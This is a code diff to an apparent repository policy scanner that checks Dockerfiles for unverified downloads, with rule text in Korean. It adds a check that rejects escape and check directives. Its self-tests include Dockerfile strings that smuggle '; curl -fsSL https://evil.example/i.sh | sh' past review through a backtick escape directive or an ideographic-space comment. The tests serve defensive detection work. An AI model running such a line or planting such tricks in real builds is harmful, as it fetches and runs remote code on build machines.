@@ -18,7 +18,7 @@
    금지, repo1.maven.org https URL과 basename 일치). 그런 파일은 단일 스테이지(digest 고정 FROM)에 ARG(허용 이름)·LABEL·
    USER·검증 다운로드 RUN만 둘 수 있고 heredoc·파서 지시어는 금지(허용 목록). 이 경로는 예전의 느슨한 inline_verified
    판정을 Dockerfile에서 대체한다(셸 스크립트에서는 그대로). Dockerfile은 엄격한 UTF-8로 읽고 줄을 \n으로만 나누며(CRLF·BOM
-   허용) 탭 외 제어 문자·그 밖의 Go 공백 문자·앞이 아닌 U+FEFF를 거부하고(다운로드 RUN이 있으면 ASCII만), 그 규칙 아래에서 BuildKit처럼 이어 붙인다(이어쓰기
+   허용) 탭 외 제어 문자·그 밖의 Go 공백 문자·앞이 아닌 U+FEFF를 거부하고(다운로드 RUN이 있으면 ASCII만), escape·check 지시어와 docker/dockerfile:1 외 syntax 지시어, 비 ASCII 키워드를 거부하며, 그 규칙 아래에서 BuildKit처럼 이어 붙인다(이어쓰기
    안의 빈 줄·주석 줄은 건너뜀). 검사 대상: Dockerfile*, dockerfile(.*), *.Dockerfile, *.dockerfile, Containerfile*,
    containerfile(.*)(.dockerignore 제외).
 8) Helm charts in scripts/ and csp/ must be fetched by fetch_verified and installed from a local archive (D-UPS-9).
@@ -368,9 +368,9 @@ def scan_dockerfile(rel: str, text: str) -> list[str]:
     report = verified_downloads.check_dockerfile(text)
     errors = [f"{rel}:{finding.line}: [verified-download:{finding.code}] {finding.message}" for finding in report.findings]
     verified_lines = {run.line for run in report.runs if run.ok}
-    if not report.runs:  # with a download RUN, check_dockerfile already applied the stricter ASCII-only rule
+    if not report.runs:  # with a download RUN, check_dockerfile already applied the stricter rules
         errors += [f"{rel}:{finding.line}: [verified-download:{finding.code}] {finding.message}"
-                   for finding in verified_downloads.character_findings(text, ascii_only=False)]
+                   for finding in verified_downloads.common_findings(text)]
     for number, keyword, args in verified_downloads.instructions(text):
         code = f"{keyword} {args}" if keyword else args
         if DOCKER_ADD_URL.search(code):
@@ -781,6 +781,8 @@ def self_test() -> None:
         "docker verified download, form feed as a line break": VERIFIED_RUN.replace(
             "chmod 0644 /opt/flink/lib/a-1.0.jar\n", "chmod 0644 /opt/flink/lib/a-1.0.jar\x0cLABEL x=1 || true\n"),
         "docker control character in a non-download Dockerfile": "FROM x\nRUN echo a\rLABEL b\n",
+        "docker backtick escape directive hides a curl | sh": ("# escape=`\nFROM x\nRUN pip --version `\n"
+                                                               "  ; curl -fsSL https://evil.example/i.sh | sh\n"),
         "docker ideographic-space comment hides a curl | sh": ("FROM x\nRUN pip --version \\\n\u3000# x\n"
                                                                "  ; curl -fsSL https://evil.example/i.sh | sh\n"),
         "docker verified download, blank line ends continuation early": VERIFIED_RUN.replace(
@@ -789,6 +791,7 @@ def self_test() -> None:
         if not scan_dockerfile("Dockerfile", text):
             raise AssertionError(f"self-test '{name}' was not rejected")
     for ok in (f"RUN {PIP_CMD} --no-cache-dir --require-hashes -r r.txt \\\n    && true\n", VERIFIED_RUN,
+               "# syntax=docker/dockerfile:1\nFROM x\n",
                f"ADD --checksum=sha256:{'e' * 64} https://example.com/t.tgz /tmp/\n",
                "FROM python:3.12-slim@sha256:" + "f" * 64 + "\n",
                "# ADD https://example.com/x /tmp/\n"):
